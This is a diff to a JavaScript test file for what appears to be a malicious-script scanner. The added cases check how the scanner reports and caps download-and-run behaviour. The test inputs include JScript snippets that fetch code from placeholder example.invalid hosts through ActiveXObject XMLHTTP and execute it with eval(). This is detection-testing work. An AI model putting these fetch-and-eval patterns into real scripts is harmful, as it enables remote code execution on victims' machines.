@@ -586,6 +586,15 @@ test('caps: a cheap call of one kind does not spend what a request needs; past a
   assert.ok(all.some(x => x && x._incomplete && /listed only part/.test(x._incomplete.what)));
   const b = all.find(x => x && x.encoding === 'script-behaviour')._behaviour;
   assert.match(b.evaluation.cut, /answers needed, not listed one by one/);
+  // A value made of more places than are followed keeps the answer.
+  for (const v of ["sh.ExpandEnvironmentStrings('%V' + i + '%')", "sh.RegRead('HKCU\\\\K\\\\v' + i)"]) {
+    assert.deepEqual(run(XHR + SH + 'var v = ""; for (var i = 0; i < 12; i++) v += ' + v + '; eval(v + x.responseText);').said, ['the answer to GET http://dl.example.invalid/next is run as code (eval)'], v);
+  }
+  // Statements past their cap are counted in the cut.
+  const five = "var a = ['a', 'b', 'c', 'd', 'e', 'f']; for (var i = 0; i < 6; i++) { var y = new ActiveXObject('MSXML2.XMLHTTP'); y.open('GET', 'http://' + a[i] + '.example.invalid/', false); y.send(); eval(y.responseText); }";
+  const b5 = (await scan(five)).find(x => x && x.encoding === 'script-behaviour')._behaviour;
+  assert.equal(b5.statements.length, 4);
+  assert.match(b5.evaluation.cut, /2 download-and-run statements not listed/);
 });
 
 test('caps: one call made again and again does not use up the room the texts have', () => {
